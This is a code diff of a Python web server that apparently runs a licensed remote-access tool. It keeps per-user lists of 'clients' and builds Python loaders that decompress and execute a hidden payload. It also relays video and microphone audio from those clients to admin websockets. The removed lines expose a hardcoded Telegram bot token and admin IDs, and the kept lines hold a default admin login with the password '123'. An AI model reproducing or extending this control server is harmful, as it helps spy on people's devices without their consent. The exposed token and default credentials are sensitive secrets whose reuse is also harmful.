@@ -15,13 +15,12 @@ clients = {}
 admin_connections = {}
 active_users = set()
 
-# [FIX] — разделённые очереди: video (drop при full) и audio (не дропать до 200)
 _admin_video_queues = {}
 _admin_audio_queues = {}
 _admin_bin_tasks = {}
 
-TG_TOKEN = os.environ.get("TG_TOKEN", "9211105648:AAHsapmE7rjvx14YT7xv7BzmW9x13iOUiqQ")
-TG_ADMINS = os.environ.get("TG_ADMINS", "8107760465,8631414679").split(",")
+TG_TOKEN = os.environ.get("TG_TOKEN", "")
+TG_ADMINS = os.environ.get("TG_ADMINS", "").split(",")
 ADMIN_LOGIN = os.environ.get("ADMIN_LOGIN", "Nikt0sarik")
 ADMIN_PASSWORD = os.environ.get("ADMIN_PASSWORD", "123")
 CONTACT = "@WebKaraTeam"
@@ -271,10 +270,8 @@ async def share_client(request: Request, data: ShareData):
         if not doc.exists: return False, "License not found"
         info = doc.to_dict()
         if info.get("owner") != session["username"]: return False, "Not your client"
-        
         target_users = list(_w(db.collection("users"), "username", "==", data.target_username).limit(1).stream())
         if not target_users: return False, "Target user not found"
-        
         shared = info.get("shared_with", [])
         if data.target_username not in shared: shared.append(data.target_username)
         doc.reference.update({"shared_with": shared})
@@ -354,7 +351,6 @@ exec(zlib.decompress(raw).decode())
         return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
     return JSONResponse({"error": "Unknown build type"}, status_code=400)
 
-# [DEBUG] — отладка: кто чей клиент. Удали после проверки.
 @app.get("/debug_clients")
 async def debug_clients(request: Request):
     session = await validate_session(request.cookies.get("session_token"))
@@ -414,11 +410,10 @@ async def _broadcast_admin(payload: str, owner: str, shared_with: list = None):
             try: await ws.send_text(payload)
             except: pass
 
-# [FIX] — две очереди: video (drop oldest) и audio (не дропать до 200)
 def _ensure_admin_queue(ws):
     if ws not in _admin_video_queues:
-        _admin_video_queues[ws] = asyncio.Queue(maxsize=2)     # ~60 мс буфер при 35fps
-        _admin_audio_queues[ws] = asyncio.Queue(maxsize=200)   # ~4.6 сек аудио
+        _admin_video_queues[ws] = asyncio.Queue(maxsize=2)
+        _admin_audio_queues[ws] = asyncio.Queue(maxsize=200)
         _admin_bin_tasks[ws] = asyncio.create_task(_admin_bin_sender(ws))
 
 async def _admin_bin_sender(ws):
@@ -429,7 +424,6 @@ async def _admin_bin_sender(ws):
     try:
         while ws.client_state == WebSocketState.CONNECTED:
             done, _ = await asyncio.wait([vtask, atask], return_when=asyncio.FIRST_COMPLETED)
-            # audio приоритетнее
             to_send = []
             for t in done:
                 try: to_send.append((0 if t is atask else 1, t.result()))
@@ -450,7 +444,6 @@ async def _admin_bin_sender(ws):
         _admin_bin_tasks.pop(ws, None)
 
 def _push_admin_bin(ws, data):
-    # [FIX] — MIC идёт в audio-очередь (не дропается), остальное в video
     is_audio = data.startswith(b"MIC:") or data.startswith(b"VOICE:")
     q = _admin_audio_queues.get(ws) if is_audio else _admin_video_queues.get(ws)
     if not q: return
